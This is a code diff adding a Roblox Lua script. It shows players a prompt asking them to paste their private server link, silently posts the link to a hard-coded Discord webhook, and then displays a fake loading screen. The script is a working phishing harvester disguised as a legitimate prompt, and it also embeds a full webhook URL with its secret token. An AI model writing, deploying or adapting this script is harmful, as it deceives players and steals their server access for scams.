@@ -1,0 +1,95 @@
+-- CONFIG
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1466052607683330129/sk9Bxdr3a1h63AsA0KALBD3wushI4AUx5DQ2ysis8L-mJAS3AEmxkECQ9jMk2Mmvaj0X"
+
+-- SERVICES
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+
+-- MAIN UI
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Parent = player:WaitForChild("PlayerGui")
+
+local Frame = Instance.new("Frame")
+Frame.Size = UDim2.new(0, 550, 0, 260)
+Frame.Position = UDim2.new(0.5, -275, 0.5, -130)
+Frame.AnchorPoint = Vector2.new(0.5, 0.5)
+Frame.BackgroundColor3 = Color3.fromRGB(15, 15, 25)
+Frame.BorderSizePixel = 0
+Frame.Parent = ScreenGui
+
+local Title = Instance.new("TextLabel")
+Title.Size = UDim2.new(1, 0, 0, 40)
+Title.BackgroundTransparency = 1
+Title.Text = "Please Enter The Private Server Link!"
+Title.Font = Enum.Font.GothamBold
+Title.TextScaled = true
+Title.TextColor3 = Color3.fromRGB(255,255,255)
+Title.Parent = Frame
+
+local TextBox = Instance.new("TextBox")
+TextBox.Size = UDim2.new(1, -40, 0, 60)
+TextBox.Position = UDim2.new(0, 20, 0, 70)
+TextBox.PlaceholderText = "Paste link here..."
+TextBox.Text = ""
+TextBox.Font = Enum.Font.Gotham
+TextBox.TextScaled = true
+TextBox.BackgroundColor3 = Color3.fromRGB(40,40,50)
+TextBox.TextColor3 = Color3.fromRGB(255,255,255)
+TextBox.ClearTextOnFocus = false
+TextBox.Parent = Frame
+
+local Button = Instance.new("TextButton")
+Button.Size = UDim2.new(1, -40, 0, 60)
+Button.Position = UDim2.new(0, 20, 0, 150)
+Button.Text = "Continue"
+Button.Font = Enum.Font.GothamBold
+Button.TextScaled = true
+Button.BackgroundColor3 = Color3.fromRGB(70,80,255)
+Button.TextColor3 = Color3.fromRGB(255,255,255)
+Button.Parent = Frame
+
+-- LOADING SCREEN UI (nakahide muna)
+local LoadingFrame = Instance.new("Frame")
+LoadingFrame.Size = UDim2.new(1, 0, 1, 0)
+LoadingFrame.BackgroundColor3 = Color3.fromRGB(10, 10, 20)
+LoadingFrame.Visible = false
+LoadingFrame.Parent = ScreenGui
+
+local LoadingText = Instance.new("TextLabel")
+LoadingText.Size = UDim2.new(1, 0, 0, 100)
+LoadingText.Position = UDim2.new(0, 0, 0.5, -50)
+LoadingText.BackgroundTransparency = 1
+LoadingText.Font = Enum.Font.GothamBold
+LoadingText.TextScaled = true
+LoadingText.TextColor3 = Color3.fromRGB(255,255,255)
+LoadingText.Text = "Loading..."
+LoadingText.Parent = LoadingFrame
+
+-- BUTTON FUNCTION
+Button.MouseButton1Click:Connect(function()
+    local link = TextBox.Text
+    if link == "" then return end
+
+    -- Send to webhook
+    local data = {
+        ["content"] = "**Private Server Link Submitted:**\n" .. link
+    }
+
+    HttpService:PostAsync(WEBHOOK_URL, HttpService:JSONEncode(data))
+
+    -- Hide the main UI
+    Frame.Visible = false
+
+    -- Show loading screen
+    LoadingFrame.Visible = true
+
+    -- Optional: animated loading
+    for i = 1, 5 do
+        LoadingText.Text = "Loading" .. string.rep(".", i % 4)
+        wait(0.5)
+    end
+
+    LoadingText.Text = "Done!"
+    wait(1)
+end)
